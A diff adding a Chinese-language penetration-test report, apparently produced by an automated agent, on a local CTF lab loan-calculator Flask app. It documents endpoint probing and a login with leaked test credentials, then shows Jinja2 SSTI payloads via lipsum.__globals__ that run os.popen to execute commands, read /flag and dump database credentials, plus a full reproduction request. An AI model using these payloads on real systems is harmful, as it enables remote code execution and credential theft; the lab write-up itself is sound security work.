@@ -1,0 +1,258 @@
+# Jinja2 SSTI 渗透测试报告
+
+## 1. 概述
+
+### 1.1 任务目标
+
+对目标 http://127.0.0.1:32785/ 进行渗透测试，识别服务端模板注入(SSTI)漏洞，获取 flag 值。
+
+### 1.2 目标环境
+
+| 项目 | 详情 |
+|------|------|
+| 目标 URL | http://127.0.0.1:32785/ |
+| Web 服务器 | Apache/2.4.67 (Debian) |
+| 后端框架 | Flask (Python) + Jinja2 模板引擎 |
+| 数据库 | MySQL (mysql+pymysql://root:***@db/database) |
+| 应用类型 | 贷款计算器 (Loan Calculator) |
+| 认证方式 | Session Cookie (Flask signed session) |
+
+### 1.3 初始信息收集
+
+通过 simple_crawler 发现以下端点：
+
+| # | URL | 说明 |
+|---|-----|------|
+| 1 | / | 根路径 |
+| 2 | /login | 登录页面 |
+| 3 | /static/css/bootstrap.min.css | 静态资源 |
+| 4 | /static/css/style.css | 静态资源 |
+
+## 2. 执行计划
+
+任务采用分层递进策略：
+
+1. **动态端点 SSTI 注入点识别**：对 / 和 /login 的多个输入位（GET 参数、POST body、HTTP 头）逐一发送模板探测 payload。
+2. **静态资源隐藏信息收集**：审查 CSS 文件中是否泄露隐藏路由或模板语法线索。
+3. **Jinja2 沙箱逃逸与命令执行**：在确认注入点后，执行沙箱逃逸链获取系统命令执行能力并读取 flag。
+4. **漏洞清单整理与风险记录输出**：汇总所有发现，上报安全风险。
+
+## 3. 执行过程与结果
+
+### 3.1 未认证攻击面探测（子任务 1-1-1, 1-1-3, 1-1-4）
+
+#### 3.1.1 /login POST JSON Body 测试
+
+- **方法**: POST /login, Content-Type: application/json
+- **Payload**: `{"username":"{{7*7}}","password":"{{7*8}}"}`
+- **响应**: 400 Bad Request（服务端不接受 application/json 格式）
+- **结论**: 不存在 SSTI。
+
+#### 3.1.2 /login POST form-encoded 测试
+
+- **方法**: POST /login, Content-Type: application/x-www-form-urlencoded
+- **Payload**: username={{7*7}}&password={{7*8}}
+- **响应**: 200 OK，返回标准登录页 HTML，无 49 或 56 出现
+- **结论**: 不存在 SSTI。
+
+#### 3.1.3 /login GET 参数测试
+
+- **方法**: GET /login?msg={{7*7}}
+- **响应**: 200 OK，标准登录页，无表达式求值
+- **结论**: 不存在 SSTI。
+
+#### 3.1.4 /login HTTP 头测试
+
+- **测试位**: Referer、User-Agent、Cookie
+- **Payload**: {{7*7}} 注入各头部
+- **响应**: 302 重定向（test:test 认证成功），响应中无 49
+- **结论**: 不存在 SSTI。
+
+#### 3.1.5 根路径 / 测试
+
+- **方法**: GET /?q={{7*7}}, GET /?name={{7*8}}, POST / (JSON body)
+- **响应**: 全部返回 302 重定向至 /login（认证拦截在前）
+- **结论**: 未认证状态下不存在 SSTI。
+
+#### 3.1.6 附加发现
+
+- 登录页面 HTML 注释泄露测试账号：`<!-- TODO: Delete the testing account (test:test). -->`
+- 使用 test:test 成功登录，获取 Session Cookie：`eyJ1c2VyX2lkIjoxfQ.aq5SOw.d6Ig6TnaQG8eioiS2MTz4ZV6VBc`
+- 登录后 302 重定向至 /home
+
+### 3.2 静态资源审查（子任务 1-2-1, 1-2-2）
+
+#### 3.2.1 bootstrap.min.css
+
+- **文件大小**: 220,780 字节
+- **版本确认**: 标准 Bootstrap v5.3.0-alpha1
+- **搜索模式**: `{{`, `{%`, `/api/`, `/debug/`, `/admin/`, `/flag`, `TODO`, `FIXME`, `secret`, `password`
+- **匹配结果**: 0 条
+- **结论**: 无隐藏信息，不适用 SSTI 测试。
+
+#### 3.2.2 style.css
+
+- **文件大小**: 792 字节
+- **内容**: 项目自定义登录页样式（.login-container, .input-group, button 等）
+- **搜索模式**: 同上四类目标模式
+- **匹配结果**: 0 条
+- **结论**: 无隐藏信息，不适用 SSTI 测试。
+
+### 3.3 认证后端点探测与注入点确认（子任务 1-1-2）
+
+携带 Session Cookie 访问认证后页面，发现以下新端点：
+
+| 端点 | 类型 | SSTI |
+|------|------|------|
+| /home | HTML 导航页 | 否 |
+| /profile | HTML 表单页 (POST) | 否 |
+| /loan_details | HTML + JS (AJAX 调用 /total_loan_payments) | 否 |
+| /total_loan_payments | JSON 格式响应 | **是** |
+| /logout | 会话终止 | 不适用 |
+
+**关键发现**: /loan_details 页面中的 JavaScript 代码揭示了 AJAX 调用：
+
+```javascript
+$.ajax({
+    url: '/total_loan_payments',
+    type: 'GET',
+    data: {
+        principal: loanAmount,
+        payment: monthlyPayment,
+        term: loanTerm
+    },
+    success: function(data) {
+        const obj = JSON.parse(data);
+        ...
+    }
+});
+```
+
+**注入点确认**:
+
+- **请求**: `GET /total_loan_payments?principal={{7*7}}&payment=212.47&term=60`
+- **响应**: `{ "loan_principal": "49", "monthly_payment": "212.47", "loan_term_amount": "60", "total_loan_payments": "12748.2" }`
+- **验证**: `{{7*8}}` 返回 56，`{{''.__class__}}` 返回 `<class 'str'>`，`{%if 1%}YES{%endif%}` 返回 YES
+- **边界**: payment 和 term 参数因服务端类型校验（期望数字）拦截，注入非数字值返回 400 Bad Request
+
+### 3.4 沙箱逃逸与 Flag 获取（子任务 1-3-1, 1-3-2）
+
+#### 3.4.1 环境判定
+
+| 测试项 | 结果 | 含义 |
+|--------|------|------|
+| `{{7*7}}` | 49 | 表达式求值确认 |
+| `{{''.__class__}}` | `<class 'str'>` | 属性访问可用 |
+| `{%if 1%}YES{%endif%}` | YES | 语句块语法可用 |
+| `{{7*7` (断语法) | 500 (无 traceback) | Flask DEBUG=False |
+
+**结论**: 目标使用普通 Jinja2 Environment（非 SandboxedEnvironment），无需绕过沙箱属性过滤器。
+
+#### 3.4.2 逃逸链执行
+
+**利用路径**: `lipsum.__globals__` 直接获取 os 模块
+
+**命令执行确认**:
+- Payload: `{{lipsum.__globals__['os'].popen('id').read()}}`
+- 输出: `uid=33(www-data) gid=33(www-data) groups=33(www-data)`
+
+**Flag 定位**:
+- Payload: `{{lipsum.__globals__['os'].popen('find / -maxdepth 2 -name "*flag*" -type f 2>/dev/null').read()}}`
+- 输出: `/flag`
+
+**Flag 读取**:
+- Payload: `{{lipsum.__globals__['os'].popen('cat /flag').read()}}`
+- 输出: `flag{5bb951bd-42ac-4fb5-918d-c82c340ffb1c}`
+
+#### 3.4.3 附带信息泄露（通过 {{config}}）
+
+| 配置项 | 值 |
+|--------|-----|
+| SECRET_KEY | your_secret_key |
+| SQLALCHEMY_DATABASE_URI | mysql+pymysql://root:ssti_loan_calculator@db/database |
+| DEBUG | False |
+
+## 4. 漏洞详情
+
+### 4.1 主漏洞
+
+| 字段 | 内容 |
+|------|------|
+| 漏洞类型 | Jinja2 Server-Side Template Injection -> Remote Code Execution |
+| 严重度 | Critical |
+| 注入点 | GET /total_loan_payments, 参数 principal |
+| 认证要求 | 需要有效 session cookie |
+| 执行权限 | www-data (uid=33) |
+| 完整 Payload | `{{lipsum.__globals__['os'].popen('cat /flag').read()}}` |
+
+### 4.2 复现请求
+
+```
+GET /total_loan_payments?principal=%7B%7Blipsum.__globals__%5B%27os%27%5D.popen%28%27cat+%2Fflag%27%29.read%28%29%7D%7D&payment=212.47&term=60 HTTP/1.1
+Host: 127.0.0.1:32785
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.aq5SOw.d6Ig6TnaQG8eioiS2MTz4ZV6VBc
+```
+
+### 4.3 复现响应
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+
+        { "loan_principal": "flag{5bb951bd-42ac-4fb5-918d-c82c340ffb1c}" ,"monthly_payment": "212.47", "loan_term_amount": "60", "total_loan_payments": "12748.2" }
+```
+
+### 4.4 附带风险
+
+| 风险 | 严重度 | 说明 |
+|------|--------|------|
+| 测试账号硬编码 | Low | HTML 注释泄露 test:test |
+| SECRET_KEY 弱 | High | 值为 your_secret_key，可伪造 session |
+| 数据库凭据泄露 | High | MySQL root 密码通过模板注入暴露 |
+
+## 5. FACTS 端点逐条结论
+
+| # | URL | SSTI 结论 | 依据 |
+|---|-----|-----------|------|
+| 1 | / | 不存在 | 未认证时 302 重定向，GET 参数/路径/POST body 均无模板反射 |
+| 2 | /login | 不存在 | POST JSON 返回 400；form POST、GET 参数、Referer/UA/Cookie 头均无求值输出 |
+| 3 | /static/css/bootstrap.min.css | 不适用 | 标准 Bootstrap v5.3.0-alpha1，grep 全模式 0 匹配 |
+| 4 | /static/css/style.css | 不适用 | 792 字节自定义样式，四类目标模式全部无匹配 |
+
+## 6. 结论
+
+本次渗透测试成功利用 Jinja2 服务端模板注入漏洞实现远程代码执行，以 www-data 权限读取了 /flag 文件。
+
+**Flag**: `flag{5bb951bd-42ac-4fb5-918d-c82c340ffb1c}`
+
+攻击路径为：未认证端点穷尽 -> HTML 注释发现测试凭据 -> 登录后定位 JSON 接口 -> principal 参数确认 SSTI -> 非沙箱环境直接通过 lipsum.__globals__ 获取 os 模块执行命令。
+
+该漏洞的根因是开发者将用户可控输入（GET 参数 principal）直接嵌入 Jinja2 模板字符串进行渲染以构建 JSON 响应，且未启用 SandboxedEnvironment，导致攻击者可获得完整的系统命令执行能力。
+
+## 7. 工具调用统计
+
+| 子任务 | 工具调用次数 | 成功 | 失败 |
+|--------|-------------|------|------|
+| 1-1-1 login POST JSON | 6 | 6 | 0 |
+| 1-1-2 认证后端点 | 6 | 6 | 0 |
+| 1-1-3 根路径 | 4 | 4 | 0 |
+| 1-1-4 login GET/Header | 4 | 4 | 0 |
+| 1-2-1 bootstrap.css | 2 | 2 | 0 |
+| 1-2-2 style.css | 1 | 1 | 0 |
+| 1-3-1 基础 payload | 8 | 8 | 0 |
+| 1-3-2 沙箱逃逸 | 7 | 7 | 0 |
+| **合计** | **38** | **38** | **0** |
+
+## 8. 参考文件索引
+
+各子任务详细执行日志和工具调用记录保存于以下路径：
+
+- task_1-1-1_login_post_json_ssti/task_1_1_1_login_post_json_ssti_result_summary.txt
+- task_1-1-2_认证后home端点及隐藏api_ssti/task_1_1_2_认证后home端点及隐藏api_ssti_result_summary.txt
+- task_1-1-3_root_get_param_ssti/task_1_1_3_root_get_param_ssti_result_summary.txt
+- task_1-1-4_login_get_header_ssti/task_1_1_4_login_get_header_ssti_result_summary.txt
+- task_1-2-1_bootstrap_css_review/task_1_2_1_bootstrap_css_review_result_summary.txt
+- task_1-2-2_style_css_review/task_1_2_2_style_css_review_result_summary.txt
+- task_1-3-1_basic_payload_confirmation/task_1_3_1_basic_payload_confirmation_result_summary.txt
+- task_1-3-2_sandbox_escape_chain/task_1_3_2_sandbox_escape_chain_result_summary.txt
+- task_1-4_risk_output_summary/task_1_4_risk_output_summary_result_summary.txt
